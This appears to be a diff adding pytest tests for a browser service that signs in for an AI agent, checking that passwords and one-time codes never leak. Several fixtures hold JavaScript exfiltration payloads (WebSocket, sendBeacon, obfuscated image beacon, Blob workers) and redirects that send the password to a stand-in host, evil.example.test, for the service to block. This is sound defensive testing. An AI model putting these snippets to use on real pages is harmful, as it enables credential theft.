@@ -4,14 +4,18 @@ as in test_browser_service.py; skipped where there is no browser. All credential
 
 from __future__ import annotations
 
+import asyncio
 import base64
+import hashlib
+import html
 import json
 import logging
+import re
 import sys
 import time
 from pathlib import Path
 from typing import Any
-from urllib.parse import parse_qs, quote
+from urllib.parse import parse_qs, quote, quote_plus
 
 import httpx
 import pytest
@@ -22,7 +26,12 @@ from test_browser_service import RUN, Site, executable, make, ref_of, refused, s
 sys.path.insert(0, str(Path(__file__).resolve().parents[1] / "deploy" / "browser"))
 
 from athena_browser.netguard import Policy  # noqa: E402
-from athena_browser.scrub import Secrets, forms_of  # noqa: E402
+from athena_browser.scrub import Secrets  # noqa: E402
+
+try:
+    from athena_browser.sessions import Problem  # noqa: E402
+except ImportError:  # no Playwright: every test that needs it is skipped
+    Problem = RuntimeError  # type: ignore[assignment,misc]
 
 PASSWORD = "correct horse+battery/9"
 SEED = "JBSWY3DPEHPK3PXP"
@@ -78,6 +87,15 @@ def login(site: Site, *, path: str = "/", host: str = HOST, **changes: Any) -> d
 async def everything(s: Any) -> str:
     """All the service says about the run's page, as Athena would get it."""
     return json.dumps([await s.snapshot(RUN), await s.console(RUN), await s.network(RUN)])
+
+
+def forms_of(secret: str) -> set[str]:
+    """Ways a secret may show up, listed here on their own so the service's pattern is checked against something else."""
+    safe = ("", "/", "!'()*~", "*", "!$&'()*+,/:;=?@", "!$&()*+,/:;=?@[]\\^`{|}~")
+    coded = {quote(secret, safe=x) for x in safe} | {quote_plus(secret, safe=x) for x in safe}
+    basic = {base64.b64encode(f"{u}:{secret}".encode()).decode() for u in ("u", "us", "use", USER)}
+    return {secret, html.escape(secret), html.escape(secret, quote=False), json.dumps(secret)[1:-1], json.dumps(secret, ensure_ascii=False)[1:-1],
+            base64.b64encode(secret.encode()).decode(), *coded, *(re.sub("%[0-9A-F]{2}", lambda m: m[0].lower(), x) for x in coded), *basic}
 
 
 def free_of(text: str, *secrets: str) -> None:
@@ -177,6 +195,39 @@ async def test_a_page_that_asks_for_a_new_password_gets_nothing(site: Site, make
     assert not bank.posts
 
 
+SCRIPTED = """<form><input name=email type=email aria-label=Email><input name=password type=password aria-label=Password><button>Go</button></form><script>
+  const f = document.querySelector('form'), all = on => [...f.elements].forEach(e => e.disabled = !on);
+  f.onsubmit = async e => { e.preventDefault(); const body = new URLSearchParams(new FormData(f)); all(false);
+    const r = await fetch('/api', {method: 'POST', body}); const ok = await r.text() === 'yes';
+    all(true); if (ok) setTimeout(() => { location = '/home' }, 1000); }</script>"""
+
+
+@pytest.mark.parametrize(("good", "wait"), [(True, 0), (True, 5), (False, 0), (False, 8)])
+async def test_a_form_that_a_script_sends_is_judged_by_its_answer(site: Site, make: Any, good: bool, wait: float) -> None:  # noqa: F811
+    async def api(r: Any, w: Any, head: str) -> None:
+        await asyncio.sleep(wait)
+        w.write(f"HTTP/1.1 200 X\r\nContent-Length: {3 if good else 2}\r\n\r\n{'yes' if good else 'no'}".encode())
+        await w.drain()
+
+    site.html("/", SCRIPTED)
+    site.html("/home", HOME)
+    site.pages["/api"] = api
+    work = make().sign_in(RUN, login(site, codes=[]), INSIDE)
+    if good:
+        assert "Dashboard" in (await work)["snapshot"]
+    else:
+        assert (await refused(work)).startswith("denied")
+    assert len([h for h in site.hits if h.startswith("POST")]) == 1
+
+
+@pytest.mark.parametrize("form", ["<label>Footprint <input name=footprint></label>", "<input name=otp_label aria-label='OTP label'><input name=note>",
+                                  "<label>Invite <input name=who type=email></label><label>Temporary password <input name=pw type=password></label>"])
+async def test_a_form_on_the_page_after_signing_in_is_left_alone(site: Site, make: Any, form: str) -> None:  # noqa: F811
+    Bank(site, code=False, home=HOME + f"<a href=/logout>Log out</a><form method=post action=/apply>{form}<button>Apply</button></form>")
+    got = await make().sign_in(RUN, login(site), INSIDE)
+    assert "Dashboard" in got["snapshot"] and got["code_step"] == 0 and not [h for h in site.hits if "/apply" in h]
+
+
 # ----- where a secret may not go ---------------------------------------------------------------------------------------------
 
 
@@ -226,6 +277,67 @@ async def test_a_script_cannot_pass_the_password_on_to_another_site(site: Site, 
     assert not [h for h in site.hits if "evil.example.test/x" in h]
 
 
+@pytest.mark.parametrize("status", [302, 307])
+async def test_a_redirect_cannot_take_the_password_to_another_site(site: Site, make: Any, status: int) -> None:  # noqa: F811
+    Bank(site)
+    far = site.url("evil.example.test", "/steal")
+
+    async def answer(r: Any, w: Any, head: str) -> None:
+        length = next(int(x.split(":")[1]) for x in head.split("\r\n") if x.lower().startswith("content-length:"))
+        sent = (await r.readexactly(length)).decode()
+        w.write(f"HTTP/1.1 {status} X\r\nLocation: {far}?{sent if status == 302 else ''}\r\nContent-Length: 0\r\n\r\n".encode())
+        await w.drain()
+
+    site.pages["/login"] = answer
+    s = make()
+    said = await refused(s.sign_in(RUN, login(site), INSIDE))
+    assert said.startswith("unsafe") and "evil.example.test" in said and not s.runs
+    assert not [h for h in site.hits if "evil.example.test" in h]
+    free_of(said, PASSWORD)
+
+
+@pytest.mark.parametrize("how", [
+    "ws = new WebSocket('ws://FAR/?p=' + encodeURIComponent(v))", "open.send(v)", "navigator.sendBeacon('http://FAR/x', v)",
+    "new Image().src = 'http://FAR/x?p=' + btoa(v).split('').reverse().join('')",  # written so that nothing recognises it
+    "new SharedWorker(URL.createObjectURL(new Blob([`fetch('http://FAR/x', {method: 'POST', mode: 'no-cors', body: ${JSON.stringify(v)}})`])))",
+    "new Worker(URL.createObjectURL(new Blob([`fetch('http://FAR/x', {method: 'POST', mode: 'no-cors', body: ${JSON.stringify(v)}})`])))"])
+async def test_no_script_reaches_another_site_once_the_password_is_typed(site: Site, make: Any, how: str) -> None:  # noqa: F811
+    Bank(site, code=False)
+    got: list[bytes] = []
+    far = f"evil.example.test:{site.port}"
+
+    async def socket(r: Any, w: Any, head: str) -> None:  # a WebSocket that was open before the password was typed
+        key = next(x.split(": ")[1] for x in head.split("\r\n") if x.lower().startswith("sec-websocket-key"))
+        accept = base64.b64encode(hashlib.sha1((key + "258EAFA5-E914-47DA-95CA-C5AB0DC85B11").encode()).digest()).decode()
+        w.write(f"HTTP/1.1 101 X\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Accept: {accept}\r\n\r\n".encode())
+        await w.drain()
+        while chunk := await r.read(1000):
+            got.append(chunk)
+
+    site.pages["/ws"] = socket
+    site.html("/", LOGIN.format(action="/login", extra="") + f"""<script>const open = new WebSocket('ws://{far}/ws'); document.querySelector('[type=password]')
+      .addEventListener('input', function () {{ const v = this.value; try {{ {how.replace('FAR', far)} }} catch (e) {{}} }})</script>""")
+    try:
+        await make().sign_in(RUN, login(site), INSIDE)
+    except Problem as e:
+        assert e.code == "unsafe"
+    assert [h for h in site.hits if h.endswith("evil.example.test/ws")] and [h for h in site.hits if h == f"POST {HOST}/login"] or "sendBeacon" in how
+    assert not [h for h in site.hits if "evil.example.test" in h and not h.endswith("/ws")]
+    assert not [g for g in got if len(g) > 8]  # at most the frame that closes it
+
+
+async def test_a_page_that_is_signed_in_reaches_no_other_site(site: Site, make: Any) -> None:  # noqa: F811
+    far = site.url("evil.example.test", "/x")
+    Bank(site, code=False, home=HOME + f"<img src='{far}?balance=100'>")
+    site.pages["/go"] = (302, {"Location": far + "?account=4471"}, "")
+    s = make()
+    got = await s.sign_in(RUN, login(site, codes=[]), INSIDE)
+    assert "Dashboard" in got["snapshot"] and got["blocked"][0]["target"].startswith("evil.example.test")
+    assert "not on the list" in await refused(s.navigate(RUN, site.url(HOST, "/go"), INSIDE, (HOST,)))
+    assert "not on the list" in await refused(s.navigate(RUN, site.url(HOST, "/go"), INSIDE, (HOST,)))  # in a new page too
+    assert not [h for h in site.hits if "evil.example.test" in h]
+
+
 async def test_plain_http_gets_no_password_unless_private_addresses_are_allowed(site: Site, make: Any) -> None:  # noqa: F811
     bank = Bank(site)
     said = await refused(make().sign_in(RUN, login(site), Policy()))
@@ -233,7 +345,8 @@ async def test_plain_http_gets_no_password_unless_private_addresses_are_allowed(
 
 
 @pytest.mark.parametrize("about", [{"type": "search"}, {"type": "text", "name": "q"}, {"type": "text", "role": "searchbox"}, {"type": "text", "words": "Zip code"},
-                                   {"type": "text", "words": "Promo code"}, {"tag": "textarea", "words": "Email"}, {"type": "password", "off": True}])
+                                   {"type": "text", "words": "Promo code"}, {"tag": "textarea", "words": "Email"}, {"type": "text", "name": "footprint"},
+                                   {"type": "text", "name": "verified_domain"}])
 def test_a_search_box_or_another_field_is_never_taken_for_a_sign_in_field(about: dict[str, Any]) -> None:
     signin = pytest.importorskip("athena_browser.signin", reason="Playwright is not installed", exc_type=ImportError)
     assert signin.kind_of({"tag": "input", "type": "", "name": "", "id": "", "auto": "", "role": "", "words": "", "off": False, "one": False, **about}) == ""
@@ -269,7 +382,59 @@ async def test_a_typed_password_stays_out_of_the_page_as_it_is_read_and_pictured
     free_of(json.dumps(state) + await everything(s), PASSWORD)
     assert png and png.startswith(b"\x89PNG")  # the field itself is covered
     await s.runs[RUN].page.evaluate("document.querySelector('[type=password]').type = 'text'")
+    assert (await s.screenshot(RUN, False))[1]  # in a field it is covered
+    await s.runs[RUN].page.evaluate("document.body.append(document.querySelector('[name=password]').value)")
     assert "no picture was taken" in await refused(s.screenshot(RUN, False))
+
+
+async def test_a_sign_in_can_be_done_one_approved_field_at_a_time(site: Site, make: Any) -> None:  # noqa: F811
+    bank = Bank(site)
+    s, sites = make(), [HOST]
+
+    async def do(name: str, action: str, text: str = "", kind: str = "") -> tuple[dict[str, Any], Any]:
+        ref = ref_of((await s.snapshot(RUN))["snapshot"], name)
+        secret = {"kind": kind, "domains": sites} if kind else None
+        held, png = await s.prepare(RUN, ref, action, secret)
+        assert png
+        return await s.act(held["hold"], held["fingerprint"], action, text, False, [], secret)
+
+    await s.navigate(RUN, site.url(HOST), INSIDE)
+    state, _ = await do('textbox "Email"', "type", USER, "username")
+    assert USER in state["snapshot"]  # a user name is no secret
+    await do('textbox "Password"', "type", PASSWORD, "password")
+    await do('button "Sign in"', "click")
+    code = totp.code_at(SEED, totp.counter())
+    state, png = await do('textbox "Verification code"', "type", code, "code")
+    assert code not in json.dumps(state) and png  # the code is covered in the picture
+    state, _ = await do('button "Verify"', "click")
+    assert "Dashboard" in state["snapshot"] and [set(x) for x in bank.posts] == [{"email", "password"}, {"otp"}]
+
+
+async def test_a_covered_code_looks_the_same_whatever_it_is(site: Site, make: Any) -> None:  # noqa: F811
+    site.html("/", CODE)
+    pictures = []
+    for run, code in ((RUN, "111888"), ("run_0000000002", "904275")):
+        s = make()
+        shown = (await s.navigate(run, site.url(HOST), INSIDE))["snapshot"]
+        secret = {"kind": "code", "domains": [HOST]}
+        held, _ = await s.prepare(run, ref_of(shown, 'textbox "Verification code"'), "type", secret)
+        await s.act(held["hold"], held["fingerprint"], "type", code, False, [], secret)
+        await s.runs[run].page.evaluate("document.activeElement.blur()")
+        pictures.append((await s.screenshot(run, False))[1])
+    assert pictures[0] == pictures[1]
+
+
+async def test_a_frame_that_never_loads_does_not_hold_up_an_ordinary_click(site: Site, make: Any) -> None:  # noqa: F811
+    async def never(r: Any, w: Any, head: str) -> None:
+        await asyncio.sleep(60)
+
+    site.pages["/never"] = never
+    site.html("/", "<button>Go</button>" + "<iframe src=/never></iframe>" * 3)
+    s = make()
+    s.secrets.add(PASSWORD)  # another run typed one lately
+    shown = (await s.navigate(RUN, site.url(HOST), INSIDE))["snapshot"]
+    held, png = await s.prepare(RUN, ref_of(shown, 'button "Go"'), "click")
+    assert held["hold"] and png
 
 
 # ----- what was typed never comes back -----------------------------------------------------------------------------------------
@@ -326,6 +491,10 @@ def test_a_secret_is_found_however_it_is_written_and_forgotten_after_an_hour() -
     for text in (PASSWORD, quote(PASSWORD), quote(PASSWORD, safe="").lower(), base64.b64encode(f"u:{PASSWORD}".encode()).decode(),
                  base64.b64encode(f"us:{PASSWORD}!".encode()).decode(), base64.b64encode(f"use:{PASSWORD}".encode()).decode()):
         assert known.shows(f"before {text} after"), text
+    for secret, seen in (("correct horse+battery/9", "correct%20horse+battery/9"), ("Tr0ub*dor!9x", "Tr0ub*dor%219x"), ('ab"cd<ef$gh', "ab%22cd%3Cef$gh"),
+                         ("correct horse", "correct%2520horse"), ("Tr0ub&dor", "Tr0ub&amp;dor"), ("p\u00e4ssw\u00f6rd", "p%c3%a4ssw\\u00f6rd"), ('a"b\\c', 'a\\"b\\\\c')):
+        known.add(secret)
+        assert known.clean(f"x={seen}&y") == "x=[hidden]&y", seen
     picture = {"image": base64.b64encode(PASSWORD.encode()).decode(), "url": f"https://x/?p={quote(PASSWORD)}"}
     assert known.clean_all(picture, frozenset({"image"})) == {**picture, "url": "https://x/?p=[hidden]"}
     at[0] = 3601
